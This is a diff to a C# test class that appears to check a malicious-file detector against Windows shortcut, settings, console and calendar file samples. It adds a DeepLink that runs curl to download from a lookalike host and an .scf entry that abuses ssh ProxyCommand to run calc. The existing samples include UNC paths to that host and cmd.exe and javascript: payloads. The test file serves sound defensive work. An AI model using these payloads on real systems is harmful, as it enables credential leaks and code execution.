@@ -39,6 +39,8 @@ public sealed class WindowsFileTests
     [InlineData("a.url", "From: a@b.example\r\nTo: c@d.example\r\nSubject: x\r\n[InternetShortcut]\r\nURL=\\\\files.sign-in.cfd\\a.exe\r\n", "Internet Shortcut", "NL-YARA-022")]
     [InlineData("a.scf", "[Shell]\r\nIconFile=\\\\files.sign-in.cfd@SSL\\share\\a.ico\r\n", "Windows Settings File", "NL-YARA-022")]
     [InlineData("a.settingcontent-ms", "<PCSettings><DeepLink>%windir%\\system32\\cmd.exe /c calc.exe</DeepLink></PCSettings>", "Windows Settings File", "NL-YARA-023")]
+    [InlineData("a.settingcontent-ms", "<PCSettings><DeepLink>curl -o a.dat https://files.sign-in.cfd/a</DeepLink></PCSettings>", "Windows Settings File", "NL-YARA-023")]
+    [InlineData("a.scf", "[Shell]\r\nCommand=ssh.exe -o ProxyCommand=calc x\r\n", "Windows Settings File", "NL-YARA-023")]
     [InlineData("a.msc", "<MMC_ConsoleFile><String ID=\"1\">javascript:alert(1)</String></MMC_ConsoleFile>", "Windows Settings File", "NL-YARA-023")]
     [InlineData("a.ics", "BEGIN:VCALENDAR\r\nBEGIN:VALARM\r\nATTACH:file://files.sign-in.cfd/share/a.wav\r\nEND:VALARM\r\nEND:VCALENDAR\r\n", "Calendar Invitation", "NL-YARA-022")]
     [InlineData("a.ics", "BEGIN:VCALENDAR\r\nATTACH:\\\\files.sig\r\n n-in.cfd\\share\\a.docx\r\nEND:VCALENDAR\r\n", "Calendar Invitation", "NL-YARA-022")]
